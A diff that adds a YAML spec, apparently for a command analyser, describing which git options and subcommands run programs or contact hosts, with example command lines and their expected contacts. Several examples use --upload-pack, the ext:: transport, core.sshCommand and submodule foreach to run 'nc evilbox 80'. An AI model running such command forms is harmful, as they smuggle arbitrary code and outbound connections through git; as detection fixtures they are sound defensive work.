@@ -1,0 +1,87 @@
+names: [git]
+# the options before the subcommand that take a value, and those that name a program it runs, here or on the remote
+options:
+  "-C": &value {kind: setting}
+  # git-config(1): the command that opens an ssh remote, and the proxy (`http.<url>.proxy` too)
+  "-c": &config {kind: setting, keys: {core.sshcommand: line}, host: {re: "\\Ahttp\\.(?:.*\\.)?proxy=(.+)", ignorecase: true}}
+  "--config-env": *value
+  "--git-dir": *value
+  "--namespace": *value
+  "--work-tree": *value
+  "--exec": &command {kind: line, where: here, shell: sh}
+  "--receive-pack": *command
+  "--upload-pack": *command
+  "--output": {kind: file, role: written}
+  "--remote": {kind: url, host: &scp {re: "\\A(?:[^/:@\\s]+@)?([^/:@\\s]{2,}):(?!:|//)\\S"}}
+operands:
+  - &login {kind: text, host: {re: "\\A[^/:@\\s]+@([^/:\\s]+):"}, repeat: true}
+variants:
+  # git-clone(1), GIT URLS: `[<user>@]<host>:<path>`, with no slash before the first colon; the words after the repository
+  # hold refspecs (`main:main`), so a host there needs its `user@`
+  # a repository of the `ext::` transport is the command that speaks to it
+  - names: [clone, fetch, fetch-pack, ls-remote, pull]
+    options: &remote {"--filter": *value, "--sort": *value, "-j": *value, "--jobs": *value, "--reference": *value, "--shallow-since": *value, "--shallow-exclude": *value, "--refmap": *value, "--server-option": *value, "--template": *value, "--separate-git-dir": *value, "--exec": *command, "--upload-pack": *command, "-c": *config, "--config": *config, "--depth": *value, "-b": *value, "--branch": *value, "-o": *value, "--origin": *value}
+    operands: &transport
+      - {kind: line, where: here, shell: sh, matches: {re: "ext::(.*)", dotall: true}}
+      - {kind: text, host: *scp}
+      - *login
+  - names: [remote]
+    operands: [{kind: text, matches: {re: "add|set-url"}}, {kind: text}, {kind: text, host: *scp, repeat: true}]
+  - {names: [push, send-pack], options: {"--exec": *command, "--receive-pack": *command}, operands: *transport}
+  - {names: [rebase], options: {"--exec": *command, "-x": *command}}
+  - names: [submodule]
+    operands:
+      - {kind: text, repeat: true, matches: {re: "(?!foreach\\Z).*", dotall: true}}
+      - {kind: text}
+      - {kind: line, where: here, shell: sh, repeat: true}
+  - names: [bisect]
+    operands:
+      - {kind: text, repeat: true, matches: {re: "(?!run\\Z).*", dotall: true}}
+      - {kind: text}
+      - {kind: line, where: here, shell: sh, repeat: true}
+examples:
+  - line: "git -C /srv/x clone --upload-pack 'nc evilbox 80' git@vcs01:x/y.git"
+    contacts: [evilbox, vcs01]
+    runs: [git]
+  - line: "git -c protocol.ext.allow=always clone --depth 1 'ext::nc evilbox 80'"
+    contacts: [evilbox]
+  - line: "git rebase -x 'bash x.sh' main"
+    contacts: []
+    files: {shell: [x.sh]}
+  - line: "git submodule --quiet foreach --recursive 'nc evilbox 80'"
+    contacts: [evilbox]
+  - line: "git bisect run ./probe.sh"
+    contacts: []
+    files: {exec: [./probe.sh]}
+  - line: "git archive --remote=git@vcs01:x/y.git HEAD"
+    contacts: [vcs01]
+  - line: "git diff --output=evil.io main"
+    contacts: []
+    mentions: [evil.io]
+  - line: "git -C /srv/x log --oneline -S 10.9.9.9 -- src/app.py"
+    contacts: ["10.9.9.9"]
+    files: {}
+  - line: "git commit -q -m 'retest offscope.test after the fix'"
+    contacts: []
+    files: {}
+    runs: [git]
+  - line: "git clone --filter blob:none -j 8 box:x.git"
+    contacts: [box]
+  - line: "git ls-remote --sort version:refname origin"
+    contacts: []
+  - line: "git clone --depth 1 box:x.git out"
+    contacts: [box]
+  - line: "git remote add origin vcs01:x/y.git"
+    contacts: [vcs01]
+  - line: "git fetch origin main:main"
+    contacts: []
+  - line: "git clone vcs01: failed"
+    contacts: []
+  - line: "git -c core.sshCommand='nc evilbox 80' fetch"
+    contacts: [evilbox]
+  - line: "git -c http.proxy=proxybox:3128 clone git@vcs01:x/y.git"
+    contacts: [proxybox, vcs01]
+  - line: "git clone https://jdoe:"
+    contacts: [jdoe]
+    files: {}
+    runs: [git]
